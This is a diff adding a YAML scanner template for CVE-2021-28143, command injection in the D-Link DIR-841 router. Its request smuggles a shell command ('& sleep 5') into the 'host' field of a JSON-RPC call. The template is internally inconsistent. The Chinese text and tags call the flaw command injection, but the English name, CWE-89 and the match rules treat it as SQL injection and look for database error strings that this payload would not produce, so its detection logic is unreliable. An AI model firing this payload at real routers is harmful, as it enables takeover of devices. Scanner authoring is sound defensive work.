@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2449
+CVEId: CVE-2021-28143
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /jsonrpc
+    Headers: 'Content-Type: application/json'
+    PostData: '{"jsonrpc":"2.0","method":"write","params":{"id":166,"data":{"host":"''127.0.0.1 & sleep 5''","count":1,"is_ipv6":false,"max_ttl":30,"nqueries":2,"waittime":3},"save":true},"id":757}'
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Tech:
+  - dlink
+Tags:
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: D-Link DIR-841 命令注入漏洞 CVE-2021-28143
+    Description: |-
+      D-Link DIR-841 3.03和3.04 存在经过身份验证的命令注入，通过“系统工具”（ping/ping6/traceroute）命令注入，可导致攻击者进行完全控制设备。 参考链接： + https://nvd.nist.gov/vuln/detail/CVE-2021-28143 + https://github.com/vitorespf/Advisories/blob/master/DLINK-DIR-841-command-injection.txt
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: D-Link DIR-841 命令注入漏洞 CVE-2021-28143
+  en:
+    Name: D-Link SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: D-Link
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2021-28143
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
